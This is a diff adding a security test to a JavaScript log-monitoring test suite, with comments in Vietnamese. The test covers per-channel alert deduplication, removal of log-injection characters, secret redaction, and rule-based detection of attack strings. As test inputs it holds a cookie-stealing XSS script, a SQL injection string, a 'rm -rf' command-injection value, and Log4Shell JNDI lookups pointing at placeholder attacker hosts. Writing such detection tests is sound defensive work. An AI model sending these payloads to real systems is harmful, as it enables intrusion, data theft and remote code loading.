@@ -19,6 +19,8 @@ const { stopCronJobs, buildDailyDigestEmailHtml } = await import('../search-api/
 const { alertConfig, loadConfigFromSqlite, buildAlertEmailHtml, normalizeDeduplicationPattern, checkDeduplication, getEffectiveCooldownMs, markChannelAlertSent, resetAlertBackoff } = await import('../search-api/alertService.js');
 const { buildTemplatesFromLogs, getTimelineConfig } = await import('../search-api/opensearchQueries.js');
 const { buildLiveIncidentAiContext } = await import('../search-api/aiService.js');
+const { sanitizeLogEntry, parseLog } = await import('../parser/normalizer.js');
+const { checkLogLineSingle, detectRuleBased } = await import('../anomaly-engine/rule-based/detector.js');
 
 let apiBaseUrl;
 let collectorServer;
@@ -629,4 +631,48 @@ test('Rate Limiter: Trả HTTP 429 khi vượt ngưỡng đăng nhập liên ti�
     }
   }
   assert.equal(got429, true, 'Kỳ vọng nhận HTTP 429 từ authLimiter');
+});
+
+test('Alert Channel Isolation & Log Security: Tách khử trùng Discord/Email, chống Log Injection, che Secret và phát hiện mã độc', async () => {
+  // 1. Khử trùng độc lập theo từng kênh (Discord gửi không được chặn Email)
+  resetAlertBackoff();
+  const sampleErr = { service: 'auth-api', message: 'Database pool timeout at 10.0.0.5' };
+  const dDiscord = checkDeduplication(sampleErr, 'discord');
+  const dEmail = checkDeduplication(sampleErr, 'email');
+  const dEmailDup = checkDeduplication(sampleErr, 'email');
+  assert.equal(dDiscord.isDuplicate, false);
+  assert.equal(dEmail.isDuplicate, false, 'Discord gửi trước không được làm Email bị đánh dấu trùng');
+  assert.equal(dEmailDup.isDuplicate, true, 'Cùng kênh email gửi trùng trong window vẫn phải chặn');
+
+  // 2. Chống Log Injection (CRLF/ANSI) và che dữ liệu nhạy cảm
+  const rawPayload = {
+    timestamp: new Date().toISOString(),
+    service: 'gateway-api',
+    level: 'ERROR',
+    message: '\x1b[31mLogin failed\x1b[0m\n[INFO] Admin bypass password=MySecretPass123 Bearer eyJhbGciOiJIUzI1NiJ9.abc api_key=sk_test_999',
+    authHeader: 'Bearer top_secret_jwt_token'
+  };
+  const sanitized = sanitizeLogEntry(parseLog(rawPayload));
+  assert.equal(sanitized.security_sanitized, true);
+  assert.equal(/[\r\n\x1b]/.test(sanitized.message), false, 'Ký tự điều khiển/xuống dòng phải bị loại bỏ');
+  assert.equal(sanitized.message.includes('MySecretPass123'), false);
+  assert.equal(sanitized.message.includes('eyJhbGciOiJIUzI1NiJ9'), false);
+  assert.equal(sanitized.message.includes('sk_test_999'), false);
+  assert.ok(sanitized.message.includes('***REDACTED***'));
+  assert.equal(sanitized.attributes.authHeader, 'Bearer ***REDACTED***');
+
+  // 3. Phát hiện payload tấn công / mã độc (XSS, SQLi, CMDi, Log4Shell)
+  const xssRes = checkLogLineSingle({ level: 'INFO', message: '<script>alert(document.cookie)</script>' });
+  const sqliRes = checkLogLineSingle({ level: 'WARN', message: "username=' OR '1'='1 --" });
+  const cmdiRes = checkLogLineSingle({ level: 'ERROR', message: 'ping 127.0.0.1; rm -rf /tmp/test' });
+  const jndiRes = checkLogLineSingle({ level: 'INFO', message: '${jndi:ldap://malicious.site/a}' });
+  assert.equal(xssRes.is_anomaly, true);
+  assert.equal(xssRes.security_tag, 'SECURITY_XSS');
+  assert.equal(sqliRes.security_tag, 'SECURITY_SQLI');
+  assert.equal(cmdiRes.security_tag, 'SECURITY_CMDI');
+  assert.equal(jndiRes.security_tag, 'SECURITY_LOG4SHELL');
+
+  const batchRule = detectRuleBased([{ timestamp: new Date().toISOString(), level: 'INFO', message: '${jndi:rmi://attacker/obj}' }]);
+  assert.equal(batchRule.is_anomaly, true);
+  assert.ok(batchRule.reasons.some(r => r.includes('SECURITY_LOG4SHELL')));
 });
